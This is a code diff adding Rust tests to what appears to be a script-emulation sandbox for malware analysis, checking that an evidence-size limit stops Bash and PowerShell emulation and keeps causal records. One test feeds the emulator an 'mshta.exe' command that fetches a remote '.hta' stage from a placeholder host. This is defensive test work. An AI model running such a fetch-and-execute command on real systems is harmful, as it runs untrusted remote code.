@@ -1353,6 +1353,146 @@ fn synchronous_child_keeps_disk_full_as_a_process_failure() {
     assert!(result.stderr.iter().any(|line| line.contains("disk full")));
 }
 
+#[test]
+fn evidence_budget_stops_bash_before_redirecting_or_running_another_command() {
+    let mut runbox = Runbox::new_linux(AnalysisLimits {
+        max_total_evidence_bytes: 5,
+        ..AnalysisLimits::default()
+    });
+    let result = runbox.emulate(RunboxInput::LinuxShellScript(
+        "printf aGVsbG8= | base64 -d > /tmp/decoded; echo later > /tmp/later".into(),
+    ));
+
+    assert!(matches!(
+        result,
+        Err(crate::RunboxError::Bash(bash_emulator::BashError::Host(
+            emulator_core::HostError::EvidenceLimit
+        )))
+    ));
+    assert_eq!(
+        runbox.host().artifact_content(1).unwrap(),
+        Some(b"hello".to_vec())
+    );
+    assert!(runbox.host().virtual_file("/tmp/decoded").is_none());
+    assert!(runbox.host().virtual_file("/tmp/later").is_none());
+}
+
+#[test]
+fn evidence_budget_stops_powershell_after_the_triggering_artifact() {
+    let mut runbox = Runbox::new(AnalysisLimits {
+        max_total_evidence_bytes: 5,
+        ..AnalysisLimits::default()
+    });
+    let result = runbox.emulate(RunboxInput::PowerShellScript(
+        "[Convert]::FromBase64String('aGVsbG8='); Set-Content C:\\later.txt later".into(),
+    ));
+
+    assert!(matches!(
+        result,
+        Err(crate::RunboxError::PowerShell(
+            powershell_emulator::PowerShellError::Host(emulator_core::HostError::EvidenceLimit)
+        ))
+    ));
+    assert_eq!(
+        runbox.host().artifact_content(1).unwrap(),
+        Some(b"hello".to_vec())
+    );
+    assert!(runbox.host().virtual_file(r"C:\later.txt").is_none());
+}
+
+#[test]
+fn powershell_cannot_catch_evidence_exhaustion_and_continue() {
+    let mut runbox = Runbox::new(AnalysisLimits {
+        max_total_evidence_bytes: 5,
+        ..AnalysisLimits::default()
+    });
+    let result = runbox.emulate(RunboxInput::PowerShellScript(
+        "try { [Convert]::FromBase64String('aGVsbG8=') } catch { Set-Content C:\\catch.txt caught } finally { Set-Content C:\\finally.txt finished }".into(),
+    ));
+
+    assert!(matches!(
+        result,
+        Err(crate::RunboxError::PowerShell(
+            powershell_emulator::PowerShellError::Host(emulator_core::HostError::EvidenceLimit)
+        ))
+    ));
+    assert_eq!(
+        runbox.host().artifact_content(1).unwrap(),
+        Some(b"hello".to_vec())
+    );
+    assert!(runbox.host().virtual_file(r"C:\catch.txt").is_none());
+    assert!(runbox.host().virtual_file(r"C:\finally.txt").is_none());
+}
+
+#[test]
+fn synchronous_child_propagates_evidence_limit_and_keeps_causal_evidence() {
+    let mut runbox = Runbox::new(AnalysisLimits {
+        max_total_evidence_bytes: 5,
+        ..AnalysisLimits::default()
+    });
+    let result = runbox.process_request(ProcessIntent {
+        program: "powershell.exe".into(),
+        args: vec![
+            "-c".into(),
+            "[Convert]::FromBase64String('aGVsbG8=')".into(),
+        ],
+        command_line: "powershell.exe -c [Convert]::FromBase64String('aGVsbG8=')".into(),
+        origin: "test".into(),
+        depth: 1,
+        stdin: Vec::new(),
+        current_directory: String::new(),
+        causes: Vec::new(),
+    });
+
+    assert!(matches!(
+        result,
+        Err(emulator_core::HostError::EvidenceLimit)
+    ));
+    assert_eq!(
+        runbox.host().artifact_content(1).unwrap(),
+        Some(b"hello".to_vec())
+    );
+    assert!(runbox.host().snapshot().causal_edges.iter().any(|edge| {
+        matches!(edge.to, emulator_core::CausalEntity::Artifact { id: 1 })
+            && matches!(edge.from, emulator_core::CausalEntity::Process { .. })
+    }));
+    assert!(runbox.process_frames.is_empty());
+}
+
+#[test]
+fn network_artifact_keeps_its_source_when_evidence_budget_fills() {
+    let mut runbox = Runbox::new(AnalysisLimits {
+        max_total_evidence_bytes: 5,
+        ..AnalysisLimits::default()
+    });
+    runbox.host_mut().register_network_response(
+        "GET",
+        "https://example.invalid/stage.hta",
+        NetworkResponse::text("hello"),
+    );
+    let result = runbox.emulate(RunboxInput::RawCommand(
+        "mshta.exe https://example.invalid/stage.hta".into(),
+    ));
+
+    assert!(matches!(
+        result,
+        Err(crate::RunboxError::Host(
+            emulator_core::HostError::EvidenceLimit
+        ))
+    ));
+    assert_eq!(
+        runbox.host().artifact_content(1).unwrap(),
+        Some(b"hello".to_vec())
+    );
+    assert!(runbox.host().snapshot().causal_edges.iter().any(|edge| {
+        matches!(
+            edge.from,
+            emulator_core::CausalEntity::NetworkActivity { id: 1 }
+        ) && matches!(edge.to, emulator_core::CausalEntity::Artifact { id: 1 })
+            && edge.relation == emulator_core::CausalRelation::Downloaded
+    }));
+}
+
 /// Program, arguments, expected stdout, expected stderr, expected exit code.
 type ChildCase<'a> = (&'a str, &'a [&'a str], &'a [&'a str], &'a [&'a str], i32);
 
